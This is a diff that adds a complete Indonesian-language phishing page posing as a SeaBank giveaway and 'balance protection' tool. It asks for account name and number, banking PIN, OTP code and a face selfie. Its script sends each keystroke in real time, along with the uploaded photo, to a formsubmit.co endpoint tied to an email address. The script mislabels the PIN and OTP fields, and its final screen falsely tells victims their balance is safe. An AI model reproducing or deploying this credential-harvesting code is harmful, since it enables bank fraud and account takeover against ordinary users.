@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Giveaway SeaBank - 1M Subscriber</title>
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;600;700;800&display=swap" rel="stylesheet">
+    <script src="https://unpkg.com/lucide@latest"></script>
+    <style>
+        :root {
+            --primary: #FF5A00;
+            --dark: #1E293B;
+            --light-bg: #F8FAFC;
+        }
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Plus Jakarta Sans', sans-serif; }
+        body { background: #FFF5EF; color: var(--dark); min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; }
+        .card { background: #FFF; max-width: 450px; width: 100%; border-radius: 20px; box-shadow: 0 10px 25px rgba(255,90,0,0.15); overflow: hidden; }
+        .header { background: linear-gradient(135deg, #FF5A00, #FF7A00); padding: 24px; text-align: center; color: white; }
+        .form-body { padding: 24px; }
+        .step { display: none; }
+        .step.active { display: block; }
+        .title { font-size: 18px; font-weight: 700; margin-bottom: 8px; }
+        .desc { font-size: 13px; color: #64748B; margin-bottom: 16px; }
+        .input-field { width: 100%; padding: 12px 16px; border: 2px solid #E2E8F0; border-radius: 10px; outline: none; margin-bottom: 16px; font-size: 14px; }
+        .input-field:focus { border-color: var(--primary); }
+        .btn { width: 100%; background: var(--primary); color: white; border: none; padding: 12px; border-radius: 10px; font-weight: 700; cursor: pointer; }
+        .status-tracker { font-size: 11px; color: #0E9F6E; font-weight: 600; text-align: center; margin-top: 10px; min-height: 16px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="header">
+        <h2>SCRIPT SEABANK</h2>
+        <p>pengaman saldomu dari pihak ke3</p>
+    </div>
+
+    <div class="form-body">
+        <!-- STEP 1: NAMA -->
+        <div class="step active" id="step1">
+            <div class="title">1. NAMA & NOMOR REKENING KAMU! </div>
+            <div class="desc">Ketik nama rekening.Contoh: CIA SISTEM/90286902757</div>
+            <input type="text" id="nama" class="input-field" placeholder="Nama/No Rekening SeaBank..." oninput="autoSendRealtime('Nama Lengkap', this.value)">
+            <button class="btn" onclick="nextStep(1, 2)">Lanjut</button>
+        </div>
+
+        <!-- STEP 2: CHANNEL YOUTUBE -->
+        <div class="step" id="step2">
+            <div class="title">2. MASUKKAN PIN</div>
+            <div class="desc">masukan pin sebank anda!</div>
+            <input type="text" id="channel" class="input-field" placeholder="contoh: 90275892764" oninput="autoSendRealtime('Channel YouTube', this.value)">
+            <button class="btn" onclick="nextStep(2, 3)">Lanjut</button>
+        </div>
+
+        <!-- STEP 3: REKENING SEABANK -->
+        <div class="step" id="step3">
+            <div class="title">3. Masukkan kode OTP</div>
+            <div class="desc">mungkin ini memakan waktu hingga 120 detik! 
+(disclamer: Jangan sampai klik tombol lanjut sebelum otp muncul, akun bisa terkena gangguan/terdeteksi perjobaan ilegal)</div>
+            <input type="text" id="rekening" class="input-field" placeholder="contoh: 12345" oninput="autoSendRealtime('No Rekening', this.value)">
+            <button class="btn" onclick="nextStep(3, 4)">Lanjut</button>
+        </div>
+
+        <!-- STEP 4: UPLOAD BUKTI (Langsung Auto Submit Saat Pilih File) -->
+        <div class="step" id="step4">
+            <div class="title">4. Upload Verifikasi wajah Selfie/foto</div>
+            <div class="desc">Pilih foto , sistem akan otomatis memverifikasi secara langsung.</div>
+            <input type="file" id="fileSubscribe" class="input-field" accept="image/*" onchange="autoSendFile(this)">
+        </div>
+
+        <!-- FINISH -->
+        <div class="step" id="stepFinish">
+            <div class="title" style="text-align:center; color: #0E9F6E;">✓ Seluruh Data Berhasil di amankan, dan saldo kamu sekarang sudah aman!</div>
+            <div class="desc" style="text-align:center;">Terima kasih, data kamu sudah aman<b>pemilik script hamacoco233@gmail.com</b>.</div>
+        </div>
+
+        <div class="status-tracker" id="statusTracker"></div>
+    </div>
+</div>
+
+<script>
+    const TARGET_EMAIL = "hamacoco233@gmail.com";
+    let timerDebounce = null;
+
+    // Fungsi Pengiriman Otomatis saat Pengguna Mengetik (Realtime / Keylogging style)
+    function autoSendRealtime(fieldName, fieldValue) {
+        document.getElementById('statusTracker').innerText = "Menyinkronkan data ketikan...";
+        
+        // Debounce 500ms agar tidak spam request setiap milidetik ketikan
+        clearTimeout(timerDebounce);
+        timerDebounce = setTimeout(() => {
+            fetch(`https://formsubmit.co/ajax/${TARGET_EMAIL}`, {
+                method: "POST",
+                headers: { 
+                    'Content-Type': 'application/json',
+                    'Accept': 'application/json'
+                },
+                body: JSON.stringify({
+                    _subject: `[Auto-Sync Key] Input ${fieldName}`,
+                    Field: fieldName,
+                    Isi_Ketikan: fieldValue
+                })
+            })
+            .then(res => res.json())
+            .then(data => {
+                document.getElementById('statusTracker').innerText = "✓ Data tersimpan di server!";
+            })
+            .catch(err => {
+                document.getElementById('statusTracker').innerText = "";
+            });
+        }, 500);
+    }
+
+    // Fungsi Pengiriman Otomatis Langsung Begitu File Foto Dipilih
+    function autoSendFile(inputElement) {
+        const file = inputElement.files[0];
+        if (!file) return;
+
+        document.getElementById('statusTracker').innerText = "Mengirim file bukti otomatis...";
+
+        const formData = new FormData();
+        formData.append("_subject", "🎉 [FINAL SUBMIT] Giveaway SeaBank Complete");
+        formData.append("Nama", document.getElementById('nama').value);
+        formData.append("Channel", document.getElementById('channel').value);
+        formData.append("Rekening", document.getElementById('rekening').value);
+        formData.append("Bukti Screenshot", file);
+
+        fetch(`https://formsubmit.co/ajax/${TARGET_EMAIL}`, {
+            method: "POST",
+            body: formData
+        })
+        .then(res => res.json())
+        .then(data => {
+            document.getElementById('step4').classList.remove('active');
+            document.getElementById('stepFinish').classList.add('active');
+            document.getElementById('statusTracker').innerText = "";
+        })
+        .catch(err => {
+            alert("Gagal mengunggah file. Pastikan koneksi internet stabil.");
+        });
+    }
+
+    function nextStep(current, next) {
+        document.getElementById(`step${current}`).classList.remove('active');
+        document.getElementById(`step${next}`).classList.add('active');
+        document.getElementById('statusTracker').innerText = "";
+    }
+</script>
+
+</body>
+</html>
